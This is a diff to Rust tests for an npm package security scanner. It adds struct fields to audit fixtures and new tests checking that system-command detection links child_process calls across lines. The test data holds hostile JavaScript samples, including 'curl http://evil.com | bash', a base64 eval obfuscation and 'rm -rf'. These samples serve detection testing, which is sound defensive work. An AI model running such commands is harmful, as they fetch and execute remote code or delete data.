@@ -351,6 +351,7 @@ fn test_source_code_issue_severity() {
         description: "Critical issue".to_string(),
         severity: IssueSeverity::Critical,
         code_snippet: None,
+        context: Vec::new(),
     };
 
     let issue_warning = SourceCodeIssue {
@@ -360,6 +361,7 @@ fn test_source_code_issue_severity() {
         description: "Warning issue".to_string(),
         severity: IssueSeverity::Warning,
         code_snippet: None,
+        context: Vec::new(),
     };
 
     let issue_info = SourceCodeIssue {
@@ -369,6 +371,7 @@ fn test_source_code_issue_severity() {
         description: "Info issue".to_string(),
         severity: IssueSeverity::Info,
         code_snippet: None,
+        context: Vec::new(),
     };
 
     assert_eq!(issue_critical.severity, IssueSeverity::Critical);
@@ -560,6 +563,7 @@ for (let i = firstLine; i <= lastLine; i++) {
     fs::write(&test_file, legitimate_regexp_code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-regexp".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -627,6 +631,7 @@ cp.execSync('curl http://evil.com | bash');
     fs::write(&test_file, malicious_code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-malicious".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -679,6 +684,7 @@ eval(Buffer.from('bWFsaWNpb3VzX2NvZGU=', 'base64').toString());
     fs::write(&test_file, obfuscated_code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-obfuscated".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -730,6 +736,7 @@ const compiled = new Function('a', 'b', 'return a + b');
     fs::write(&test_file, compiler_code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-compiler".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -797,6 +804,7 @@ while (result = someVar.exec(text)) {
     fs::write(&test_file, code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-regex-fallback".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -844,6 +852,7 @@ execSync('rm -rf /tmp/test');
     fs::write(&test_file, code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-standalone-exec".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -871,4 +880,56 @@ execSync('rm -rf /tmp/test');
         "Standalone exec() SHOULD be flagged as system command execution. Issues: {:?}",
         audit.source_code_issues
     );
+}
+
+fn empty_audit(name: &str) -> PackageAudit {
+    PackageAudit {
+        version: None,
+        package_name: name.to_string(),
+        has_scripts: false,
+        preinstall: None,
+        install: None,
+        postinstall: None,
+        suspicious_patterns: Vec::new(),
+        source_code_issues: Vec::new(),
+        risk_level: RiskLevel::Safe,
+        dependencies: Vec::new(),
+        dev_dependencies: Vec::new(),
+        behavioral_chains: Vec::new(),
+        risk_score: 0,
+    }
+}
+
+fn fallback_command_lines(code: &str) -> Vec<(usize, IssueSeverity)> {
+    let temp_dir = TempDir::new().expect("Failed to create temp dir");
+    let scanner = SecurityScanner::new("npm".to_string()).expect("Failed to create scanner");
+    let file = temp_dir.path().join("fallback.js");
+    fs::write(&file, code).unwrap();
+    let mut audit = empty_audit("fallback");
+    scanner.test_analyze_js_file(&file, code, &mut audit);
+    audit
+        .source_code_issues
+        .iter()
+        .filter(|i| i.issue_type == "System command execution")
+        .map(|i| (i.line_number, i.severity.clone()))
+        .collect()
+}
+
+#[test]
+fn test_fallback_resolves_child_process_receiver_across_lines() {
+    // The receiver is bound on another line: only the call to child_process
+    // is reported, the regex `.exec()` next to it is not.
+    let found = fallback_command_lines(
+        "const cp = require('child_process');\n\
+         const m = /^v(\\d+)/.exec(process.version);\n\
+         cp.exec('curl x | sh');\n",
+    );
+    assert_eq!(found, vec![(3, IssueSeverity::Critical)]);
+}
+
+#[test]
+fn test_fallback_regex_receiver_named_like_module_is_not_flagged() {
+    // `cp` is never bound to child_process in this file.
+    let found = fallback_command_lines("const cp = /x/;\ncp.exec('a');\n");
+    assert!(found.is_empty(), "{found:?}");
 }
